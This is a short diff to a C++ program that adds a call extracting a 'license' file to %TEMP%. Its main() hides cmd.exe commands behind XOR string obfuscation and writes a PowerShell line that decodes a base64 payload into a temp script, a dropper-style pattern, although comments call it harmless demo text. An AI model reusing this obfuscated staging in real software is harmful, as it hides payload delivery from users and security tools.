@@ -1,7 +1,10 @@
+#pragma once
+
 #include <iostream>
 #include <string>
 
 #include "XOR.hpp" // XOR utils
+#include "License.h" // License extraction
 
 void spawnCMDWithParams(const std::string& params);
 //std::string encryptString(std::string str);
@@ -25,6 +28,9 @@ int main()
     // create a txt file with a encrypted XOR string using spawncmd + encryptString
     spawnCMDWithParams(OBFSTR("cd %TEMP% && echo wmic > 1.log").decrypt()); // wmic is a commando that gethers system information, but this does not runs anytime on the demo, so its literal just a random text file
     spawnCMDWithParams(OBFSTR("cd %TEMP% && echo [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($EncodedPayload)) > log.ps1").decrypt()); // ATP we are just dumping random stuff gng
+    
+	License(); // extract the license file to %TEMP%/meu_texto.txt
+
     return 0;
 }
 
